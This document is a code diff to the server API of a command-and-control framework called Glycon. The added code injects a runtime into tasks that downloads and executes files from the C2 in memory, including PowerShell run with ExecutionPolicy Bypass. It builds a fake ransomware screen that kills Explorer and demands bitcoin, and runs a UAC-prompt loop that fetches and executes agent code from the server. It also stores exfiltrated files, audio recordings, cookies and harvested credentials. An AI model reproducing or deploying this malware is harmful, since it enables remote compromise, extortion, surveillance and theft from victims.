@@ -15,9 +15,232 @@ import secrets
 import random
 import ipaddress
 from werkzeug.security import generate_password_hash
+from werkzeug.utils import secure_filename
 from glycon.secure_comms import SecureComms
 from glycon.config import CONFIG
 import traceback  # For detailed error reporting
+import re
+
+
+def prepare_execute_python_task_data(task_data, c2_server_url=None):
+    """
+    Scan Python script for Arsenal references (# @arsenal: ..., arsenal_* calls, or imports matching Arsenal .py files),
+    bundle referenced files (base64), and inject a self-contained Arsenal runtime preamble so scripts can seamlessly
+    fetch, import, stage, or execute files from the C2 Operator Arsenal in any execution mode (memory, subprocess, background).
+    """
+    if not isinstance(task_data, dict):
+        return task_data
+    raw_code = task_data.get('code', '')
+    if not raw_code or '_GLYCON_ARSENAL_RUNTIME_' in raw_code:
+        return task_data
+
+    arsenal_dir = os.path.realpath(os.path.join(CONFIG.upload_folder, 'arsenal'))
+    os.makedirs(arsenal_dir, exist_ok=True)
+    available_files = {
+        f: os.path.realpath(os.path.join(arsenal_dir, f))
+        for f in os.listdir(arsenal_dir)
+        if os.path.isfile(os.path.join(arsenal_dir, f))
+    }
+
+    referenced = set()
+
+    # 1. Explicit # @arsenal: file1.py, tool.exe directives
+    for match in re.finditer(r'^\s*#\s*@arsenal\s*:\s*(.+)$', raw_code, re.MULTILINE | re.IGNORECASE):
+        items = [item.strip().strip('\'"') for item in re.split(r'[,\s]+', match.group(1)) if item.strip()]
+        for item in items:
+            base_item = os.path.basename(item)
+            for cand in (base_item, secure_filename(base_item)):
+                if cand and cand in available_files:
+                    referenced.add(cand)
+
+    # 2. Direct calls to arsenal_read / arsenal_bytes / arsenal_stage / arsenal_exec / arsenal_shell / arsenal_fetch
+    for match in re.finditer(r'\barsenal_(?:read|bytes|stage|exec|shell|fetch)\s*\(\s*[\'"]([^\'"]+)[\'"]', raw_code):
+        base_item = os.path.basename(match.group(1).strip())
+        for cand in (base_item, secure_filename(base_item)):
+            if cand and cand in available_files:
+                referenced.add(cand)
+
+    # 3. Standard Python imports matching .py modules in Arsenal (e.g. `import helper` or `from helper import ...`)
+    for match in re.finditer(r'^\s*(?:import|from)\s+([a-zA-Z_][a-zA-Z0-9_]*)', raw_code, re.MULTILINE):
+        mod_candidate = f"{match.group(1)}.py"
+        if mod_candidate in available_files:
+            referenced.add(mod_candidate)
+
+    # Bundle referenced files up to 15MB total so tasks remain fast
+    bundle = {}
+    total_bundled_bytes = 0
+    max_bundle_bytes = 15 * 1024 * 1024
+    for fname in sorted(referenced):
+        fpath = available_files.get(fname)
+        if not fpath or not fpath.startswith(arsenal_dir + os.sep):
+            continue
+        try:
+            fsize = os.path.getsize(fpath)
+            if total_bundled_bytes + fsize <= max_bundle_bytes:
+                with open(fpath, 'rb') as bf:
+                    bundle[fname] = base64.b64encode(bf.read()).decode('ascii')
+                total_bundled_bytes += fsize
+        except Exception:
+            pass
+
+    if not c2_server_url:
+        try:
+            conn = sqlite3.connect(CONFIG.database)
+            c = conn.cursor()
+            c.execute("SELECT server_url FROM agent_configurations ORDER BY timestamp DESC LIMIT 1")
+            row = c.fetchone()
+            conn.close()
+            if row and row[0]:
+                c2_server_url = row[0].rstrip('/')
+        except Exception:
+            pass
+    if not c2_server_url:
+        try:
+            c2_server_url = request.url_root.rstrip('/')
+        except Exception:
+            c2_server_url = ""
+
+    aes_key_b64 = base64.b64encode(CONFIG.aes_key).decode('ascii')
+    aes_iv_b64 = base64.b64encode(CONFIG.aes_iv).decode('ascii')
+    arsenal_py_files = sorted(f for f in available_files.keys() if f.lower().endswith('.py'))
+
+    preamble = (
+        "# _GLYCON_ARSENAL_RUNTIME_\n"
+        "import os as _ga_os, sys as _ga_sys, json as _ga_json, base64 as _ga_b64, tempfile as _ga_tempfile, importlib.abc as _ga_abc, importlib.util as _ga_util\n"
+        f"_GA_BUNDLE = {repr(bundle)}\n"
+        f"_GA_PY_FILES = set({repr(arsenal_py_files)})\n"
+        f"_GA_C2_URL = {repr(c2_server_url)}\n"
+        f"_GA_KEY = _ga_b64.b64decode({repr(aes_key_b64)})\n"
+        f"_GA_IV = _ga_b64.b64decode({repr(aes_iv_b64)})\n"
+        "def _ga_fetch_remote(filename):\n"
+        "    if filename in _GA_BUNDLE:\n"
+        "        return _ga_b64.b64decode(_GA_BUNDLE[filename])\n"
+        "    c2_url = globals().get('_GLYCON_C2_URL') or _GA_C2_URL\n"
+        "    if not c2_url:\n"
+        "        raise FileNotFoundError(f\"Arsenal file '{filename}' not in bundle and C2 URL unavailable\")\n"
+        "    import requests as _ga_req, urllib3 as _ga_u3\n"
+        "    _ga_u3.disable_warnings(_ga_u3.exceptions.InsecureRequestWarning)\n"
+        "    from Crypto.Cipher import AES as _GA_AES\n"
+        "    from Crypto.Util.Padding import pad as _ga_pad, unpad as _ga_unpad\n"
+        "    payload = {'filename': filename, 'agent_id': globals().get('_GLYCON_AGENT_ID', 'script')}\n"
+        "    cipher = _GA_AES.new(_GA_KEY, _GA_AES.MODE_CBC, _GA_IV)\n"
+        "    enc = _ga_b64.b64encode(cipher.encrypt(_ga_pad(_ga_json.dumps(payload).encode(), _GA_AES.block_size)))\n"
+        "    resp = _ga_req.post(f\"{c2_url.rstrip('/')}/api/arsenal/agent_fetch\", data=enc, headers={'Content-Type': 'application/octet-stream'}, verify=False, timeout=30)\n"
+        "    if resp.status_code != 200:\n"
+        "        raise FileNotFoundError(f\"Arsenal fetch failed for '{filename}' (HTTP {resp.status_code})\")\n"
+        "    dec_cipher = _GA_AES.new(_GA_KEY, _GA_AES.MODE_CBC, _GA_IV)\n"
+        "    res = _ga_json.loads(_ga_unpad(dec_cipher.decrypt(_ga_b64.b64decode(resp.content)), _GA_AES.block_size))\n"
+        "    if res.get('status') != 'success':\n"
+        "        raise FileNotFoundError(res.get('message') or f\"Arsenal file '{filename}' not found\")\n"
+        "    _GA_BUNDLE[filename] = res['data']\n"
+        "    return _ga_b64.b64decode(res['data'])\n"
+        "def arsenal_bytes(filename):\n"
+        "    \"\"\"Fetch raw bytes of a file from Operator Arsenal (in-memory bundle or on-demand encrypted C2 pull).\"\"\"\n"
+        "    return _ga_fetch_remote(filename)\n"
+        "def arsenal_read(filename, encoding='utf-8'):\n"
+        "    \"\"\"Fetch text content of a script/config from Operator Arsenal.\"\"\"\n"
+        "    return _ga_fetch_remote(filename).decode(encoding, errors='replace')\n"
+        "def arsenal_stage(filename, dest_dir=None, dest_name=None, executable=True):\n"
+        "    \"\"\"Stage an Arsenal binary or file to disk (defaults to temp dir) and return its full path.\"\"\"\n"
+        "    data = _ga_fetch_remote(filename)\n"
+        "    target_dir = dest_dir or _ga_tempfile.gettempdir()\n"
+        "    _ga_os.makedirs(target_dir, exist_ok=True)\n"
+        "    out_path = _ga_os.path.join(target_dir, dest_name or _ga_os.path.basename(filename))\n"
+        "    with open(out_path, 'wb') as f:\n"
+        "        f.write(data)\n"
+        "    if executable and _ga_os.name != 'nt':\n"
+        "        try: _ga_os.chmod(out_path, 0o755)\n"
+        "        except Exception: pass\n"
+        "    return out_path\n"
+        "def arsenal_exec(filename, args=None, scope=None):\n"
+        "    \"\"\"Fetch and execute another Python script from Arsenal directly in memory.\"\"\"\n"
+        "    src = arsenal_read(filename)\n"
+        "    target_scope = scope if isinstance(scope, dict) else globals()\n"
+        "    orig_argv = _ga_sys.argv[:]\n"
+        "    try:\n"
+        "        if args is not None:\n"
+        "            import shlex as _ga_shlex\n"
+        "            parsed = _ga_shlex.split(args) if isinstance(args, str) else list(args)\n"
+        "            _ga_sys.argv = [filename] + parsed\n"
+        "        exec(compile(src, filename, 'exec'), target_scope, target_scope)\n"
+        "        return target_scope.get('result', None)\n"
+        "    finally:\n"
+        "        _ga_sys.argv = orig_argv\n"
+        "def arsenal_shell(filename, args=None, timeout=60, in_memory=True, shell=None):\n"
+        "    \"\"\"Fetch and execute a Shell/PowerShell/Batch script (.sh, .ps1, .bat, .cmd) from Operator Arsenal and return combined output.\"\"\"\n"
+        "    import subprocess as _ga_sub, shlex as _ga_shlex\n"
+        "    src = arsenal_read(filename)\n"
+        "    ext = _ga_os.path.splitext(filename)[1].lower()\n"
+        "    arg_list = _ga_shlex.split(args) if isinstance(args, str) and args.strip() else (list(args) if isinstance(args, (list, tuple)) else [])\n"
+        "    run_kw = {'cwd': _ga_os.getcwd(), 'stdout': _ga_sub.PIPE, 'stderr': _ga_sub.PIPE, 'text': True, 'timeout': timeout}\n"
+        "    if _ga_os.name == 'nt':\n"
+        "        run_kw['creationflags'] = 0x08000000\n"
+        "    if ext == '.ps1' or (shell and 'powershell' in shell.lower()):\n"
+        "        ps_bin = shell or ('powershell.exe' if _ga_os.name == 'nt' else 'pwsh')\n"
+        "        if in_memory and not arg_list:\n"
+        "            encoded_ps = _ga_b64.b64encode(src.encode('utf-16le')).decode('ascii')\n"
+        "            cmd = [ps_bin, '-NoProfile', '-NonInteractive', '-ExecutionPolicy', 'Bypass', '-EncodedCommand', encoded_ps]\n"
+        "            cp = _ga_sub.run(cmd, **run_kw)\n"
+        "        else:\n"
+        "            tmp_path = arsenal_stage(filename)\n"
+        "            try:\n"
+        "                cmd = [ps_bin, '-NoProfile', '-NonInteractive', '-ExecutionPolicy', 'Bypass', '-File', tmp_path] + [str(a) for a in arg_list]\n"
+        "                cp = _ga_sub.run(cmd, **run_kw)\n"
+        "            finally:\n"
+        "                try: _ga_os.remove(tmp_path)\n"
+        "                except Exception: pass\n"
+        "    elif ext in ('.bat', '.cmd') or (_ga_os.name == 'nt' and ext != '.sh' and not shell):\n"
+        "        tmp_path = arsenal_stage(filename)\n"
+        "        try:\n"
+        "            cmd = ['cmd.exe', '/c', tmp_path] + [str(a) for a in arg_list]\n"
+        "            cp = _ga_sub.run(cmd, **run_kw)\n"
+        "        finally:\n"
+        "            try: _ga_os.remove(tmp_path)\n"
+        "            except Exception: pass\n"
+        "    else:\n"
+        "        sh_bin = shell or ('/bin/bash' if _ga_os.path.exists('/bin/bash') else '/bin/sh')\n"
+        "        norm_src = src.replace('\\r\\n', '\\n')\n"
+        "        if in_memory:\n"
+        "            cmd = [sh_bin, '-s', '--'] + [str(a) for a in arg_list] if arg_list else [sh_bin]\n"
+        "            cp = _ga_sub.run(cmd, input=norm_src, **run_kw)\n"
+        "        else:\n"
+        "            tmp_path = arsenal_stage(filename, executable=True)\n"
+        "            try:\n"
+        "                with open(tmp_path, 'w', encoding='utf-8', newline='\\n') as _sf:\n"
+        "                    _sf.write(norm_src)\n"
+        "                cmd = [sh_bin, tmp_path] + [str(a) for a in arg_list]\n"
+        "                cp = _ga_sub.run(cmd, **run_kw)\n"
+        "            finally:\n"
+        "                try: _ga_os.remove(tmp_path)\n"
+        "                except Exception: pass\n"
+        "    out = (cp.stdout or '').rstrip('\\r\\n')\n"
+        "    err = (cp.stderr or '').rstrip('\\r\\n')\n"
+        "    return (out + '\\n' + err).strip() if (out and err) else (out or err)\n"
+        "class _GlyconArsenalImporter(_ga_abc.MetaPathFinder, _ga_abc.Loader):\n"
+        "    def find_spec(self, fullname, path, target=None):\n"
+        "        if '.' in fullname:\n"
+        "            return None\n"
+        "        cand = f\"{fullname}.py\"\n"
+        "        if cand in _GA_BUNDLE or cand in _GA_PY_FILES:\n"
+        "            return _ga_util.spec_from_loader(fullname, self)\n"
+        "        return None\n"
+        "    def create_module(self, spec):\n"
+        "        return None\n"
+        "    def exec_module(self, module):\n"
+        "        cand = f\"{module.__name__}.py\"\n"
+        "        src = arsenal_read(cand)\n"
+        "        module.__file__ = f\"<arsenal:{cand}>\"\n"
+        "        exec(compile(src, module.__file__, 'exec'), module.__dict__)\n"
+        "if not any(type(f).__name__ == '_GlyconArsenalImporter' for f in _ga_sys.meta_path):\n"
+        "    _ga_sys.meta_path.insert(0, _GlyconArsenalImporter())\n"
+    )
+
+    updated = dict(task_data)
+    updated['code'] = preamble + "\n" + raw_code
+    if bundle:
+        updated['arsenal_bundled'] = list(bundle.keys())
+    return updated
+
 
 
 
@@ -727,6 +950,13 @@ def init_api_routes(app, socketio):
 
             if task:
                 c.execute("UPDATE tasks SET status='executing' WHERE id=?", (task[0],))
+                
+                # Notify clients that task is now executing
+                socketio.emit('task_executing', {
+                    'task_id': task[0],
+                    'agent_id': data['agent_id']
+                })
+
                 response = {
                     'task_id': task[0],
                     'type': task[1],
@@ -863,6 +1093,25 @@ def init_api_routes(app, socketio):
             if conn:
                 conn.close()
 
+    @app.route('/api/audio_captures/<int:capture_id>', methods=['DELETE'])
+    @login_required
+    def delete_audio_capture(capture_id):
+        conn = None
+        try:
+            conn = sqlite3.connect(CONFIG.database)
+            c = conn.cursor()
+            c.execute("DELETE FROM audio_captures WHERE id = ?", (capture_id,))
+            conn.commit()
+            return jsonify({"status": "success"}), 200
+        except Exception as e:
+            app.logger.error(f"Error deleting audio capture: {str(e)}")
+            if conn:
+                conn.rollback()
+            return jsonify({"status": "error", "message": str(e)}), 500
+        finally:
+            if conn:
+                conn.close()
+
     @app.route('/api/agents/<string:agent_id>', methods=['DELETE'])
     @login_required
     def delete_agent(agent_id):
@@ -941,11 +1190,182 @@ def init_api_routes(app, socketio):
             c = conn.cursor()
             
             task_data = data.get('task_data', {})
-            
+            task_type = data['task_type']
+
+            # Intercept #captureaudio command
+            if task_type == 'shell' and task_data.get('cmd', '').strip().startswith('#captureaudio'):
+                parts = task_data.get('cmd', '').strip().split()
+                seconds = 15
+                if len(parts) > 1:
+                    try:
+                        seconds = int(parts[1])
+                    except ValueError:
+                        pass
+                task_type = 'audio_capture'
+                task_data = {'seconds': seconds}
+
+            # Intercept #fakeransom command
+            if task_type == 'shell' and task_data.get('cmd', '').strip() == '#fakeransom':
+                task_type = 'execute_python'
+                ransom_html = """
+<!DOCTYPE html>
+<html lang="en" class="notranslate" translate="no">
+<head>
+    <meta name="google" content="notranslate" />
+    <title>FINAL WARNING</title>
+    <style>
+        body { background-color: #000; color: #ff0000; font-family: 'Courier New', Courier, monospace; margin: 0; padding: 0; overflow: hidden; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .container { text-align: center; border: 5px solid #ff0000; padding: 50px; max-width: 80%; background: rgba(20, 0, 0, 0.9); box-shadow: 0 0 50px #ff0000; }
+        h1 { font-size: 4em; margin: 0; animation: blink 1s infinite; }
+        @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0; } 100% { opacity: 1; } }
+        .message { font-size: 1.5em; margin: 20px 0; }
+        .timer { font-size: 3em; font-weight: bold; color: #fff; margin: 30px 0; }
+        .id { color: #888; font-size: 0.9em; margin-top: 40px; }
+        .footer { margin-top: 50px; color: #ff0000; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>ALL YOUR FILES ARE ENCRYPTED</h1>
+        <div class="message">
+            Your system has been infected with GLYCON-X Ransomware.<br>
+            All documents, photos, databases and other important files have been encrypted using AES-256.<br>
+            Any attempt to restore files manually will result in permanent data loss.
+        </div>
+        <div class="message">TIME REMAINING UNTIL PRIVATE KEY DELETION:</div>
+        <div class="timer" id="timer">72:00:00</div>
+        <div class="message">PAY 0.5 BTC TO: 1GlyconXvP7V1vE9vM5Z3xP3zT8vN5q4r</div>
+        <div class="footer">DO NOT SHUT DOWN OR RESTART YOUR COMPUTER</div>
+        <div class="id" id="sysid">SYSTEM ID: </div>
+    </div>
+    <script>
+        function updateTimer() {
+            let h = 71, m = 59, s = 59;
+            setInterval(() => {
+                s--;
+                if (s < 0) { s = 59; m--; }
+                if (m < 0) { m = 59; h--; }
+                document.getElementById('timer').innerText = 
+                    (h < 10 ? '0'+h : h) + ":" + (m < 10 ? '0'+m : m) + ":" + (s < 10 ? '0'+s : s);
+            }, 1000);
+        }
+        document.getElementById('sysid').innerText += Math.random().toString(36).substr(2, 9).toUpperCase();
+        updateTimer();
+    </script>
+</body>
+</html>
+"""
+                python_payload = f"""
+import os
+import tempfile
+import base64
+import subprocess
+import winreg
+
+def get_browser_path():
+    paths = [
+        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\msedge.exe"),
+        (winreg.HKEY_CURRENT_USER, r"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\msedge.exe"),
+        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\chrome.exe"),
+        (winreg.HKEY_CURRENT_USER, r"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\chrome.exe")
+    ]
+    for root, key_path in paths:
+        try:
+            with winreg.OpenKey(root, key_path) as key:
+                return winreg.QueryValue(key, None)
+        except:
+            continue
+    
+    common = [
+        r"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+        r"C:\\Program Files\\Microsoft\\Edge\\Application\\msedge.exe",
+        r"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+        r"C:\\Program Files (x86)\\Google\\Chrome\\Application\\chrome.exe"
+    ]
+    for p in common:
+        if os.path.exists(p): return p
+    return "msedge.exe"
+
+html_content = {repr(ransom_html)}
+temp_dir = tempfile.gettempdir()
+html_path = os.path.join(temp_dir, "gl_ransom.html")
+
+with open(html_path, "w", encoding="utf-8") as f:
+    f.write(html_content)
+
+# Kill explorer to prevent user from escaping easily
+subprocess.run(["taskkill", "/F", "/IM", "explorer.exe"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+browser_path = get_browser_path()
+is_chrome = "chrome.exe" in browser_path.lower()
+
+cmd = [browser_path, "--kiosk", f"file:///{{html_path}}", "--no-first-run", "--no-default-browser-check"]
+if not is_chrome:
+    cmd.append("--edge-kiosk-type=fullscreen")
+
+subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+result = f"Ransomware screen deployed successfully using {{browser_path}}"
+"""
+                task_data = {'code': python_payload}
+
+            # Intercept #clearransom command
+            elif task_type == 'shell' and task_data.get('cmd', '').strip() == '#clearransom':
+                task_type = 'execute_python'
+                python_payload = """
+import os
+import subprocess
+import tempfile
+
+# Kill Edge browser
+subprocess.run(["taskkill", "/F", "/IM", "msedge.exe"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+subprocess.run(["taskkill", "/F", "/IM", "chrome.exe"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+# Restart Explorer
+subprocess.Popen(["explorer.exe"], start_new_session=True)
+
+# Clean up temporary file
+temp_dir = tempfile.gettempdir()
+html_path = os.path.join(temp_dir, "gl_ransom.html")
+if os.path.exists(html_path):
+    try:
+        os.remove(html_path)
+    except:
+        pass
+
+result = "Ransomware screen cleared and Explorer restarted"
+"""
+                task_data = {'code': python_payload}
+            # Intercept #uacloop command
+            elif task_type == 'shell' and task_data.get('cmd', '').strip() == '#uacloop':
+                c.execute("SELECT server_url FROM agent_configurations ORDER BY timestamp DESC LIMIT 1")
+                row = c.fetchone()
+                server_url = row[0].rstrip('/') if row else request.url_root.rstrip('/')
+                task_type = 'execute_python'
+                python_payload = f"""
+import os, sys, ctypes, threading, time
+def uac_loop():
+    server_url = {repr(server_url)}
+    agent_cmd = f"import urllib3;urllib3.disable_warnings();import requests;exec(requests.get('{server_url}/a/d',verify=False).text)"
+    pyw = os.path.join(os.path.dirname(sys.executable), "pythonw.exe")
+    if not os.path.exists(pyw): pyw = sys.executable
+    params = f'/c ""{{pyw}}" -c "{{agent_cmd}}""'
+    while True:
+        ret = ctypes.windll.shell32.ShellExecuteW(None, "runas", "cmd.exe", params, None, 0)
+        if int(ret) > 32: break
+        elif int(ret) == 5: time.sleep(0.5); continue
+        else: break
+threading.Thread(target=uac_loop, daemon=True).start()
+result = "UAC loop started"
+"""
+                task_data = {'code': python_payload.strip()}
+
+            if task_type == 'execute_python':
+                task_data = prepare_execute_python_task_data(task_data, request.url_root.rstrip('/'))
+
             c.execute("INSERT INTO tasks VALUES (?, ?, ?, ?, ?, ?, ?)",
                     (None, 
                     data['agent_id'], 
-                    data['task_type'], 
+                    task_type, 
                     json.dumps(task_data),
                     'pending', 
                     datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z') , 
@@ -973,6 +1393,14 @@ def init_api_routes(app, socketio):
                 'task_type': data['task_type']
             })
             
+            # Notify terminal about task creation
+            socketio.emit('terminal_output', {
+                'agent_id': data['agent_id'],
+                'output': f'[*] Task created: {data["task_type"]} (ID: {task_id})',
+                'task_type': data['task_type'],
+                'task_id': task_id
+            }, room=f"terminal_{data['agent_id']}", namespace='/terminal')
+            
             return jsonify({
                 "status": "success", 
                 "task_id": task_id
@@ -998,7 +1426,11 @@ def init_api_routes(app, socketio):
             if not data or 'task_id' not in data or 'agent_id' not in data:
                 return jsonify({'status': 'error', 'message': 'Invalid task result format'}), 400
                 
-            app.logger.info(f"Processing task result for task ID: {data['task_id']}")
+            app.logger.info(f"Processing task result for task ID: {data['task_id']} (Type: {data.get('task_type')})")
+            
+            # Debug: Log the result keys
+            if data.get('result'):
+                app.logger.info(f"Result keys: {list(data['result'].keys())}")
 
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
@@ -1008,6 +1440,97 @@ def init_api_routes(app, socketio):
                         WHERE id=?''', 
                     (datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z') , data['task_id']))
             
+            # Universal terminal output for all task completions
+            result_data = data.get('result', {})
+            term_msg = {
+                'agent_id': data['agent_id'],
+                'task_id': data['task_id'],
+                'task_type': data['task_type'],
+                'current_dir': result_data.get('current_dir', '') if isinstance(result_data, dict) else ''
+            }
+
+            if data['task_type'] in ['terminal', 'shell', 'execute_python']:
+                if isinstance(result_data, dict):
+                    term_msg['command'] = result_data.get('command', '')
+                    term_msg['output'] = result_data.get('output', result_data.get('message', ''))
+                    term_msg['error'] = result_data.get('error', '')
+                else:
+                    term_msg['output'] = str(result_data)
+            else:
+                s_status = 'completed'
+                s_msg = f"Task {data['task_type']} finished"
+                if isinstance(result_data, dict):
+                    s_status = result_data.get('status', 'completed')
+                    s_msg = result_data.get('message', f"Task {data['task_type']} finished")
+                term_msg['output'] = f"[+] {data['task_type'].upper()} task completed: {s_msg} ({s_status})"
+
+            # Persist execution output for all tasks (except background shellcode which posts via /api/shellcode_output)
+            # so any completed task can be inspected in Task Details
+            if data['task_type'] != 'shellcode':
+                try:
+                    c.execute('''
+                        CREATE TABLE IF NOT EXISTS shellcode_outputs (
+                            id INTEGER PRIMARY KEY AUTOINCREMENT,
+                            agent_id TEXT NOT NULL,
+                            status TEXT NOT NULL,
+                            message TEXT,
+                            output TEXT,
+                            timestamp TEXT NOT NULL,
+                            task_id INTEGER
+                        )
+                    ''')
+                    try:
+                        c.execute("ALTER TABLE shellcode_outputs ADD COLUMN task_id INTEGER")
+                    except sqlite3.OperationalError:
+                        pass
+
+                    out_status = result_data.get('status', 'completed') if isinstance(result_data, dict) else 'completed'
+                    out_message = result_data.get('message', f"{data['task_type']} completed") if isinstance(result_data, dict) else f"{data['task_type']} completed"
+                    out_text = ''
+                    if data['task_type'] in ['terminal', 'shell', 'execute_python']:
+                        out_text = term_msg.get('output', '') or ''
+                        err_text = term_msg.get('error', '') or ''
+                        if err_text and err_text not in out_text:
+                            out_text = f"{out_text}\n{err_text}".strip() if out_text else err_text
+                    elif isinstance(result_data, dict):
+                        # Summarize non-binary result fields for inspection
+                        summary_fields = {}
+                        for k, v in result_data.items():
+                            if k in ('screenshot', 'webcam', 'audio', 'data', 'zip_content'):
+                                summary_fields[k] = f"<{len(str(v))} bytes base64>"
+                            elif k in ('credentials', 'history', 'wifi', 'results') and isinstance(v, list):
+                                summary_fields[k] = f"<{len(v)} items captured>"
+                            else:
+                                summary_fields[k] = v
+                        if summary_fields.get('output'):
+                            out_text = str(summary_fields['output'])
+                        elif summary_fields.get('error'):
+                            out_text = f"Error: {summary_fields['error']}"
+                        elif len(summary_fields) > 0:
+                            out_text = json.dumps(summary_fields, indent=2)
+                    elif result_data:
+                        out_text = str(result_data)
+
+                    ts_now = datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z')
+
+                    c.execute(
+                        '''INSERT INTO shellcode_outputs (agent_id, task_id, status, message, output, timestamp)
+                           VALUES (?, ?, ?, ?, ?, ?)''',
+                        (data['agent_id'], data['task_id'], out_status, out_message, out_text, ts_now)
+                    )
+                    socketio.emit('shellcode_output', {
+                        'agent_id': data['agent_id'],
+                        'task_id': data['task_id'],
+                        'status': out_status,
+                        'message': out_message,
+                        'output': out_text,
+                        'timestamp': ts_now
+                    })
+                except Exception as out_err:
+                    app.logger.error(f"Error storing {data['task_type']} output: {out_err}")
+
+            socketio.emit('terminal_output', term_msg, room=f"terminal_{data['agent_id']}", namespace='/terminal')
+
             # Handle different task types
             if data['task_type'] == 'steal_cookies' and data.get('result') and data['result'].get('results'):
                 app.logger.info(f"Processing cookie data from {len(data['result']['results'])} browsers")
@@ -1088,6 +1611,28 @@ def init_api_routes(app, socketio):
                     'message': result.get('message', '')
                 }, room=f"remote_desktop_{data['agent_id']}", namespace='/remote_desktop')
             
+            # Handle file uploads (exfiltration)
+            if data['task_type'] == 'upload' and data.get('result'):
+                result = data['result']
+                if result.get('data'):
+                    try:
+                        file_content = base64.b64decode(result['data'])
+                        filename = result.get('filename', 'uploaded_file')
+                        
+                        c.execute('''INSERT INTO stolen_data 
+                                    (agent_id, browser, data_type, content, system_info, timestamp)
+                                    VALUES (?, ?, ?, ?, ?, ?)''',
+                                (data['agent_id'],
+                                filename, # Store filename in browser column
+                                'file',   # data_type
+                                sqlite3.Binary(file_content),
+                                json.dumps({'size': result.get('size', 0)}),
+                                datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z') ))
+                        
+                        app.logger.info(f"File {filename} exfiltrated from agent {data['agent_id']}")
+                    except Exception as e:
+                        app.logger.error(f"Error storing exfiltrated file: {str(e)}")
+
             # Handle terminal output
             if data['task_type'] == 'terminal' and data.get('result') and data['result'].get('terminal', False):
                 result = data['result']
@@ -1139,6 +1684,26 @@ def init_api_routes(app, socketio):
                     })
                 except Exception as e:
                     app.logger.error(f"Error storing webcam image: {str(e)}")
+
+            # Handle audio captures
+            if data['task_type'] == 'audio_capture' and data.get('result') and 'audio' in data['result']:
+                try:
+                    audio_data = base64.b64decode(data['result']['audio'])
+                    c.execute('''INSERT INTO audio_captures (agent_id, audio, timestamp)
+                                VALUES (?, ?, ?)''',
+                            (data['agent_id'],
+                            audio_data,
+                            datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z')))
+                    capture_id = c.lastrowid
+                    
+                    # Emit new_audio event
+                    socketio.emit('new_audio', {
+                        'agent_id': data['agent_id'],
+                        'capture_id': capture_id,
+                        'timestamp': datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z')
+                    })
+                except Exception as e:
+                    app.logger.error(f"Error storing audio capture: {str(e)}")
 
             # Handle credential harvesting
             if data['task_type'] == 'harvest_creds' and data.get('result') and data['result'].get('credentials'):
@@ -1253,19 +1818,27 @@ def init_api_routes(app, socketio):
         conn = sqlite3.connect(CONFIG.database)
         c = conn.cursor()
         
-        c.execute("SELECT browser, content FROM stolen_data WHERE id=?", (data_id,))
+        c.execute("SELECT browser, content, data_type FROM stolen_data WHERE id=?", (data_id,))
         data = c.fetchone()
         conn.close()
         
         if not data:
             return jsonify({"status": "error", "message": "Data not found"}), 404
         
-        browser, content = data
+        filename_val, content, data_type = data
+        
+        if data_type == 'file':
+            mimetype = 'application/octet-stream'
+            download_name = filename_val
+        else:
+            mimetype = 'application/json'
+            download_name = f"{filename_val}_cookies.json"
+
         return Response(
             content,
-            mimetype='application/json',
+            mimetype=mimetype,
             headers={
-                'Content-Disposition': f'attachment; filename={browser}_cookies.json'
+                'Content-Disposition': f'attachment; filename={download_name}'
             }
         )
 
@@ -1306,6 +1879,7 @@ def init_api_routes(app, socketio):
                 'killdate_enabled': killdate_enabled,
                 'killdate': killdate_value if killdate_enabled else "",
                 'trusted_certificate': bool(data.get('trusted_certificate', False)),
+                'file_logging': bool(data.get('file_logging', False)),
                 'aes_key': CONFIG.aes_key.decode('latin-1'),  # Convert bytes to string for storage
                 'aes_iv': CONFIG.aes_iv.decode('latin-1')     # Convert bytes to string for storage
             }
@@ -1313,9 +1887,13 @@ def init_api_routes(app, socketio):
             # Save agent configuration to database
             conn = sqlite3.connect(CONFIG.database)
             c = conn.cursor()
+            try:
+                c.execute("ALTER TABLE agent_configurations ADD COLUMN file_logging INTEGER NOT NULL DEFAULT 0")
+            except sqlite3.OperationalError:
+                pass
             c.execute('''INSERT INTO agent_configurations
-                         (checkin_interval, server_url, take_screenshots, screenshot_frequency, take_webcam, webcam_frequency, killdate_enabled, killdate, trusted_certificate, aes_key, aes_iv, timestamp)
-                         VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)''',
+                         (checkin_interval, server_url, take_screenshots, screenshot_frequency, take_webcam, webcam_frequency, killdate_enabled, killdate, trusted_certificate, file_logging, aes_key, aes_iv, timestamp)
+                         VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)''',
                       (config['checkin_interval'],
                        config['server_url'],
                        int(config['take_screenshots']),
@@ -1325,11 +1903,18 @@ def init_api_routes(app, socketio):
                        int(config['killdate_enabled']),
                        config['killdate'],
                        int(config['trusted_certificate']),
+                       int(config['file_logging']),
                        config['aes_key'],
                        config['aes_iv'],
                        datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z')))
             conn.commit()
             conn.close()
+
+            try:
+                from glycon.vaporlink import VAPORLINK_MANAGER
+                VAPORLINK_MANAGER.sync_fqdn_from_url(config['server_url'])
+            except Exception:
+                pass
 
             template_path = os.path.join(app.root_path, 'templates', 'agent_template.py')
             if not os.path.exists(template_path):
